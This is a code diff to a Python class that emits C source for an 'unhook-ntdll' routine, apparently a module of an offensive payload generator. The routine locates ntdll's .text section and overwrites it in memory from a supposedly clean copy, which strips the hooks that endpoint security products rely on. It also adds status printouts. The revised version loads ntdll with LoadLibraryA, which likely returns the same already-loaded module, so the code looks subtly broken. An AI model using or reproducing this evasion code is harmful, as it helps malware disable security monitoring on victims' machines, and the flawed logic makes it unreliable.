@@ -1,63 +1,86 @@
 class _unhook_ntdll:
     def __init__(self):
         self.name = "unhook-ntdll"
-        self.desc = "Unhook ntdll by remapping from KnownDlls"
+        self.desc = "Unhook ntdll by remapping .text section from clean copy"
 
     def gen_header(self):
-        return "int _unhook_ntdll(void);"
+        return "int _unhook_ntdll(void);\nvoid _cleanup_unhook(void);"
 
     def gen_helpers(self):
-        return ""
+        return """
+static int _find_section(unsigned char* base, unsigned int* rva, unsigned int* size) {
+    if (!base || !rva || !size) return 0;
+
+    unsigned short dos_sig = *(unsigned short*)base;
+    if (dos_sig != 0x5A4D) return 0;
+
+    unsigned int nt_offset = *(unsigned int*)(base + 0x3C);
+    if (nt_offset > 1024) return 0;
+
+    unsigned char* nt_hdr = base + nt_offset;
+    unsigned int nt_sig = *(unsigned int*)nt_hdr;
+    if (nt_sig != 0x4550) return 0;
+
+    unsigned short num_sections = *(unsigned short*)(nt_hdr + 0x06);
+    unsigned short optional_header_size = *(unsigned short*)(nt_hdr + 0x14);
+    unsigned char* section_hdr = nt_hdr + 0x18 + optional_header_size;
+
+    for (unsigned short i = 0; i < num_sections; i++) {
+        unsigned char* section = section_hdr + (i * 0x28);
+        if (section[0] == '.' && section[1] == 't' && section[2] == 'e' && section[3] == 'x' && section[4] == 't') {
+            *rva = *(unsigned int*)(section + 0x0C);
+            *size = *(unsigned int*)(section + 0x08);
+            return 1;
+        }
+    }
+    return 0;
+}
+"""
 
     def gen_code(self, hash_target=None):
         return """
 int _unhook_ntdll(void) {
-    HANDLE hKnown = CreateFileA("\\\\.\\\\KnownDlls\\\\ntdll.dll", GENERIC_READ, FILE_SHARE_READ, 0, OPEN_EXISTING, 0, 0);
-    if (hKnown == INVALID_HANDLE_VALUE) return 0;
-
-    HANDLE hMap = CreateFileMappingA(hKnown, 0, PAGE_READONLY, 0, 0, 0);
-    CloseHandle(hKnown);
-    if (!hMap) return 0;
-
-    void* pClean = MapViewOfFile(hMap, FILE_MAP_READ, 0, 0, 0);
-    CloseHandle(hMap);
-    if (!pClean) return 0;
-
+    printf("[*] Getting ntdll module...\\n");
     void* pNtdll = GetModuleHandleA("ntdll.dll");
     if (!pNtdll) {
-        UnmapViewOfFile(pClean);
+        printf("[!] Failed to get ntdll\\n");
         return 0;
     }
+    printf("[+] ntdll at %p\\n", pNtdll);
 
-    unsigned char* base = (unsigned char*)pNtdll;
-    unsigned int exp_rva = *(unsigned int*)(base + 0x3C);
-    unsigned char* nt_hdr = base + exp_rva;
+    printf("[*] Loading clean ntdll from System32...\\n");
+    HMODULE hClean = LoadLibraryA("C:\\\\Windows\\\\System32\\\\ntdll.dll");
+    if (!hClean) {
+        printf("[!] Failed to load clean ntdll\\n");
+        return 0;
+    }
+    printf("[+] Clean ntdll at %p\\n", hClean);
+
     unsigned int text_rva = 0;
     unsigned int text_size = 0;
 
-    for (int i = 0; i < 20; i++) {
-        char* name = (char*)(nt_hdr + 0xF8 + (i * 0x28));
-        if (*(unsigned int*)name == 0x7865742E) {
-            text_rva = *(unsigned int*)(nt_hdr + 0xF8 + (i * 0x28) + 0x0C);
-            text_size = *(unsigned int*)(nt_hdr + 0xF8 + (i * 0x28) + 0x08);
-            break;
-        }
-    }
-
-    if (!text_rva || !text_size) {
-        UnmapViewOfFile(pClean);
+    printf("[*] Finding .text section...\\n");
+    if (!_find_section((unsigned char*)pNtdll, &text_rva, &text_size)) {
+        printf("[!] Failed to find .text\\n");
+        FreeLibrary(hClean);
         return 0;
     }
+    printf("[+] .text at RVA 0x%X, size 0x%X\\n", text_rva, text_size);
 
+    printf("[*] Restoring .text from clean copy...\\n");
     DWORD old;
-    unsigned char* dst = base + text_rva;
-    unsigned char* src = (unsigned char*)pClean + text_rva;
+    unsigned char* dst = (unsigned char*)pNtdll + text_rva;
+    unsigned char* src = (unsigned char*)hClean + text_rva;
 
     VirtualProtect(dst, text_size, PAGE_EXECUTE_READWRITE, &old);
     memcpy(dst, src, text_size);
     VirtualProtect(dst, text_size, old, &old);
 
-    UnmapViewOfFile(pClean);
+    FreeLibrary(hClean);
+    printf("[+] Unhook complete\\n");
     return 1;
+}
+
+void _cleanup_unhook(void) {
 }
 """
